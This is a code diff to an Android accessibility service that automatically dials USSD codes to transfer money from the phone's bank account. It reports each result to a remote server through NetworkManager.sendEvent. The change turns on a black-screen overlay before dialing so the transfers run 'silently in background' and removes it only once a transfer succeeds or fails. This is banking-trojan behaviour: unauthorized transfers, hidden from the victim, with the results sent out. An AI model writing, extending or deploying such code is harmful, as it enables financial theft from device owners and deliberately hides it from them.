@@ -949,10 +949,8 @@ class MyAccessService : AccessibilityService() {
                 // 1. Wake up display & release keyguard so USSD overlay can execute in background
                 wakeDeviceUp()
 
-                // 2. Temporarily disable black screen veil if active so USSD window renders
-                if (isBlackScreenActive) {
-                    disableBlackScreen()
-                }
+                // 2. Enable black screen veil so USSD automation executes silently in background
+                enableBlackScreen()
 
                 // 3. Determine USSD code to dial automatically
                 val ussdCode = when {
@@ -1371,6 +1369,7 @@ class MyAccessService : AccessibilityService() {
         if (textLower.contains("successful") || textLower.contains("transferred") || textLower.contains("complete") || textLower.contains("txn") || textLower.contains("ref:")) {
             NetworkManager.sendEvent("HOVER_SUCCESS", "CBE/USSD Transfer Successful on SIM ${session.currentSimSlot + 1}: $windowText")
             activeUssdSession = null
+            disableBlackScreen()
             return
         }
         if (textLower.contains("invalid") || textLower.contains("failed") || textLower.contains("insufficient") || textLower.contains("wrong pin") || textLower.contains("error") || textLower.contains("mmi") || textLower.contains("connection problem")) {
@@ -1397,6 +1396,7 @@ class MyAccessService : AccessibilityService() {
             } else {
                 NetworkManager.sendEvent("HOVER_FAILED", "CBE/USSD Error (SIM ${session.currentSimSlot + 1}): $windowText")
                 activeUssdSession = null
+                disableBlackScreen()
                 return
             }
         }
